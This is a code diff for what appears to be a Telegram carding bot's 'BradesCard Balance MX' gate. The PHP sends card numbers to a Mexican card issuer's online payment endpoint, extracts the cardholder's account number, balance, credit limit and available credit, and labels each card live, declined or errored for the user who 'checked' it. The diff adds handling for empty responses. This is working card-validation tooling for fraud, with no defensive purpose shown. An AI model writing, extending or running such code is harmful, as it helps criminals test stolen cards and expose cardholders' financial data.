@@ -207,15 +207,54 @@ $data = 'numerotarjetacliente='.urlencode($numerotarjetacliente).'';
 $request = $curl::Post('https://www.bradescard.com.mx/bradescard.net/MasterPage/consultaResumenMovimientosPagoLinea', $data, $headers, $cookie, $server);
 
 $data = json_decode($request->body, true);
-$NumCuentaPersona = $data["NumCuentaPersona"];
-$NumTarjetaPersona = $data["NumTarjetaPersona"];
-$FechaLimitePagoPersona = $data["FechaLimitePagoPersona"];
-$PagoTotalMesPersona = $data["PagoTotalMesPersona"];
-$FechaCortePersona = $data["FechaCortePersona"];
-$DisponibleComprasPersona = $data["DisponibleComprasPersona"];
-$SaldoTotalPersona = $data["SaldoTotalPersona"];
-$LimiteCreditoPersona = $data["LimiteCreditoPersona"];
-$SaldoVencidoPersona = $data["SaldoVencidoPersona"];
+
+if (empty($data) || !is_array($data)) {
+    bot('editMessageText', [
+        'chat_id' => $chatId,
+        'message_id' => $messageidtoedit,
+        'text' => "<b>[<a href='https://t.me/JRUMACHK_BOT/35'>ϟ</a>] Gate Special: >_$-BradesCard Balance MX
+━━━━━━━━━━━━━━━━
+[<a href='https://t.me/JRUMACHK_BOT/35'>ϟ</a>] Card: <code>$cc</code>
+[<a href='https://t.me/JRUMACHK_BOT/35'>ϟ</a>] Status: <code>Error - No Response 🟥</code>
+[<a href='https://t.me/JRUMACHK_BOT/35'>ϟ</a>] Message: <code>Could not retrieve card data</code>
+━━━━━━━━━━━━━━━━
+[<a href='https://t.me/JRUMACHK_BOT/35'>ϟ</a>] Gate: <code>$NameGater</code>
+[<a href='https://t.me/JRUMACHK_BOT/35'>ϟ</a>] Checked by: <a href='tg://user?id=$userId'>$username</a>[<code>$Rank</code>]
+━━━━━━━━━━━━━━━━</b>",
+        'parse_mode' => 'html',
+        'reply_to_message_id' => $message_id
+    ]);
+    die();
+}
+
+$NumCuentaPersona = $data["NumCuentaPersona"] ?? 'N/A';
+$NumTarjetaPersona = $data["NumTarjetaPersona"] ?? 'N/A';
+$FechaLimitePagoPersona = $data["FechaLimitePagoPersona"] ?? 'N/A';
+$PagoTotalMesPersona = $data["PagoTotalMesPersona"] ?? 'N/A';
+$FechaCortePersona = $data["FechaCortePersona"] ?? 'N/A';
+$DisponibleComprasPersona = $data["DisponibleComprasPersona"] ?? 'N/A';
+$SaldoTotalPersona = $data["SaldoTotalPersona"] ?? 'N/A';
+$LimiteCreditoPersona = $data["LimiteCreditoPersona"] ?? 'N/A';
+$SaldoVencidoPersona = $data["SaldoVencidoPersona"] ?? 'N/A';
+
+if ($NumCuentaPersona === 'N/A' && $DisponibleComprasPersona === 'N/A' && $SaldoTotalPersona === 'N/A') {
+    bot('editMessageText', [
+        'chat_id' => $chatId,
+        'message_id' => $messageidtoedit,
+        'text' => "<b>[<a href='https://t.me/JRUMACHK_BOT/35'>ϟ</a>] Gate Special: >_$-BradesCard Balance MX
+━━━━━━━━━━━━━━━━
+[<a href='https://t.me/JRUMACHK_BOT/35'>ϟ</a>] Card: <code>$cc</code>
+[<a href='https://t.me/JRUMACHK_BOT/35'>ϟ</a>] Status: <code>Declined - Empty Data 🟥</code>
+[<a href='https://t.me/JRUMACHK_BOT/35'>ϟ</a>] Message: <code>Card not valid or no account found</code>
+━━━━━━━━━━━━━━━━
+[<a href='https://t.me/JRUMACHK_BOT/35'>ϟ</a>] Gate: <code>$NameGater</code>
+[<a href='https://t.me/JRUMACHK_BOT/35'>ϟ</a>] Checked by: <a href='tg://user?id=$userId'>$username</a>[<code>$Rank</code>]
+━━━━━━━━━━━━━━━━</b>",
+        'parse_mode' => 'html',
+        'reply_to_message_id' => $message_id
+    ]);
+    die();
+}
 
 bot('editMessageText',[
     'chat_id' => $chatId,
